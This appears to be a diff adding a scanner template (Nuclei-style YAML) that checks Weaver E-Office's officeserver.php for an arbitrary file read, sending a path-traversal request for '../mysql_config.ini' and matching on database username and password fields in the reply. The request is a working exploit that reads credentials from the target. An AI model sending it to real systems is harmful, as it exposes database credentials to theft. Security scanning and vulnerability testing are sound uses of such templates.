@@ -1,0 +1,25 @@
+id: weaver-officeserver-lfi
+info:
+  name: OA E-Office officeserver.php Arbitrary File Read
+  severity: high
+  tags:
+  - weaver
+  - e-cology
+  - oa
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/iweboffice/officeserver.php?OPTION=LOADFILE&FILENAME=../mysql_config.ini'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - datapassword =
+    - datauser =
+  - type: status
+    status:
+    - 200
